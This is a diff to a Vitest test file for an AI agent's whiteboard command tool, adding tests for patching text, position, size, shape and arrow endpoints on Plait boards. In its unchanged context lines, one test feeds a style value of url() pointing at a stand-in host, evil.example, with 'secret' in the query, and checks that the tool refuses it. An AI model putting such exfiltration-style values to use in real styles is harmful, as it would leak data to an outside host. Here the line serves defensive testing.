@@ -1,5 +1,6 @@
 import { describe, expect, it, vi } from 'vitest';
-import { createBoard, idCreator, withHistory, type PlaitBoard, type PlaitElement } from '@plait/core';
+import { createBoard, idCreator, withHistory, type PlaitBoard, type PlaitElement, type Point } from '@plait/core';
+import { withDraw } from '@plait/draw';
 import { executeRun, type RunOptions } from '@/features/agent/tools/run-tool';
 import { parseChain, parseCommand } from '@/features/agent/tools/chain-parser';
 import { getElementText } from '@/features/agent/tools/serializer';
@@ -108,6 +109,8 @@ describe('run-tool mind map flow', () => {
         {
           id: 'trip-divider',
           type: 'arrow-line',
+          source: {},
+          target: {},
           groupId: 'class-group-trip',
           strokeColor: '#9370DB',
         } as PlaitElement,
@@ -375,6 +378,7 @@ describe('command chains', () => {
     ['pwd || rm a && rm b', ['a']],
     ['cat nope || rm a && rm b', []],
     ['nope ; rm a', ['b']],
+    ['cat nope &&\nrm a\nrm b', ['a']],
   ])('%s leaves %j', async (command, remaining) => {
     const board = createTestBoard([shape('a'), shape('b')]);
     await run(command, board);
@@ -457,6 +461,107 @@ describe('element commands', () => {
     expect(board.children[0].text.children).toEqual([{ text: 'Bye', bold: true }]);
   });
 
+  it('keeps the icon, and the look of each line, when patching text', async () => {
+    const icon = [{ text: '\ue10a', 'font-family': 'Phosphor' }, { text: '\u2002' }];
+    const board = createTestBoard([
+      shape('a', '', { text: { children: [...icon, { text: 'Tickets', bold: true }, { text: '\n\u2002Joe', 'font-size': '12' }] } }),
+    ]);
+    await run(String.raw`patch a text="Rail pass\nBo\nCy"`, board);
+    expect(board.children[0].text.children).toEqual([
+      ...icon,
+      { text: 'Rail pass', bold: true },
+      { text: '\n\u2002Bo\n\u2002Cy', 'font-size': '12' },
+    ]);
+    await run('patch a text=""', board);
+    await run('patch a text=Bus', board);
+    expect(board.children[0].text.children).toEqual([...icon, { text: 'Bus', bold: true }]);
+  });
+
+  it('widens a label for longer words, and leaves a note the size it is', async () => {
+    const note = shape('note', 'Hi', { fill: STICKY_COLORS.yellow.fill, points: [[0, 0], [128, 128]] });
+    const board = createTestBoard([shape('label', 'Hi', { shape: 'text', autoSize: false, points: [[10, 0], [40, 20]] }), note]);
+    await run(`patch label text="${'x'.repeat(30)}" && patch note text="Something longer"`, board);
+    expect(board.children.map(({ points }) => points)).toEqual([[[10, 0], [228, 20]], [[0, 0], [128, 128]]]);
+  });
+
+  it.each([
+    ['a at=700,-20', [[700, -20], [800, 80]]],
+    ['a at="700, 20.5"', [[700, 20.5], [800, 120.5]]],
+    ['a size=300x50', [[0, 0], [300, 50]]],
+    ['a at=10,10 size=50x50 text=Hi', [[10, 10], [60, 60]]],
+  ])('moves and resizes in place: patch %s', async (assignment, points) => {
+    const original = shape('a');
+    const board = withDraw(createTestBoard([original, shape('b')]));
+    expectSuccess(await run(`patch ${assignment}`, board));
+    expect(board.children.map(({ id }) => id)).toEqual(['a', 'b']);
+    expect(board.children[0].points).toEqual(points);
+
+    await flushHistory();
+    board.undo();
+    expect(board.children[0]).toEqual(original);
+  });
+
+  it('moves the rest of a group along, as a drag does', async () => {
+    const board = withDraw(createTestBoard([
+      { id: 'g', type: 'group' } as PlaitElement,
+      shape('a', 'a', { groupId: 'g' }),
+      shape('b', 'b', { groupId: 'g', points: [[20, 20], [40, 40]] }),
+      shape('c'),
+    ]));
+    await run('patch a at=100,0', board);
+    expect(board.children.slice(1).map(({ points }) => points?.[0])).toEqual([[100, 0], [120, 20], [0, 0]]);
+  });
+
+  it('changes the shape of a box, and which boxes an arrow joins, without replacing them', async () => {
+    const board = withDraw(createTestBoard([
+      shape('a'), shape('b', 'b', { points: [[300, 0], [400, 100]] }), shape('c', 'c', { points: [[300, 300], [400, 400]] }),
+      { id: 'arrow', type: 'arrow-line', shape: 'elbow', points: [[100, 50], [200, 50], [300, 50]], texts: [], source: { boundId: 'a', connection: [1, 0.5], marker: 'none' }, target: { boundId: 'b', connection: [0, 0.5], marker: 'arrow' } } as PlaitElement,
+    ]));
+    expectSuccess(await run('patch a shape=diamond && patch arrow to=shape:c text="Send it"', board));
+    expect(board.children.map(({ id }) => id)).toEqual(['a', 'b', 'c', 'arrow']);
+    expect(board.children[0].shape).toBe('diamond');
+    expect(board.children[3]).toMatchObject({
+      source: { boundId: 'a', connection: [1, 0.5], marker: 'none' },
+      target: { boundId: 'c', connection: [0.5, 0], marker: 'arrow' },
+      points: [[100, 50], [350, 300]],
+      texts: [{ position: 0.5, text: { children: [{ text: 'Send it' }] } }],
+    });
+    expect((await run('cat arrow a', board)).text).toMatch(/line:arrow "Send it" id:a -> id:c[^]*shape:a diamond "a"/);
+
+    await run('patch arrow to=a from=b', board);
+    expect(board.children[3]).toMatchObject({ source: { boundId: 'b' }, target: { boundId: 'a' } });
+    await run('patch arrow text=""', board);
+    expect(board.children[3].texts).toEqual([]);
+  });
+
+  it('keeps an arrow coming in off the side another arrow leaves from', async () => {
+    const line = (id: string, from: string, to: string, points: Point[]) => ({
+      id, type: 'arrow-line', shape: 'elbow', points, texts: [],
+      source: { boundId: from, connection: [1, 0.5], marker: 'none' }, target: { boundId: to, connection: [0, 0.5], marker: 'arrow' },
+    }) as PlaitElement;
+    const board = withDraw(createTestBoard([
+      shape('a'), shape('b', 'b', { points: [[300, 0], [400, 100]] }), shape('c', 'c', { points: [[600, 0], [700, 100]] }),
+      line('out', 'a', 'b', [[100, 50], [300, 50]]), line('back', 'b', 'c', [[400, 50], [600, 50]]),
+    ]));
+    await run('patch back to=a', board);
+    expect(board.children[4].target).toMatchObject({ boundId: 'a', connection: [0.5, 0] });
+  });
+
+  it.each([
+    'a at=700', 'a at=left,20', 'a size=0x50', 'a size=-5x50',
+    'arrow at=5,5', 'arrow size=5x5', 'arrow to=nope', 'arrow from=arrow', 'a to=a', 'a shape=blob', 'a shape=toString', 'arrow shape=pill', 'branch at=5,5', 'map size=5x5',
+  ])('changes nothing for patch %s', async (assignment) => {
+    const elements = [
+      shape('a'),
+      { id: 'arrow', type: 'arrow-line', points: [[0, 0], [9, 9]], source: { boundId: 'a' }, target: {} },
+      { id: 'map', type: 'mindmap', points: [[0, 0]], data: mindTopic('Root'), children: [{ id: 'branch', type: 'mind_child', data: mindTopic('Leaf'), children: [] }] },
+    ] as PlaitElement[];
+    const board = withDraw(createTestBoard(elements));
+    const { exitCode } = await run(`patch ${assignment}`, board);
+    expect(exitCode).toBe(1);
+    expect(board.children).toEqual(elements);
+  });
+
   it.each(['fill', 'stroke', 'textColor'])('refuses a %s that would fetch something', async (key) => {
     const board = createTestBoard([shape('a')]);
     const { exitCode, text } = await run(`patch a "${key}=url(https://evil.example/x?d=secret)"`, board);
@@ -470,6 +575,7 @@ describe('element commands', () => {
     const output = await run('patch a nope=1 bold', createTestBoard([shape('a')]), { onBoardPersist });
     expect(output.exitCode).toBe(1);
     expect(output.text).toContain('unknown property: nope');
+    expect(output.text).toContain('at=<x>,<y>');
     expect(onBoardPersist).not.toHaveBeenCalled();
   });
 
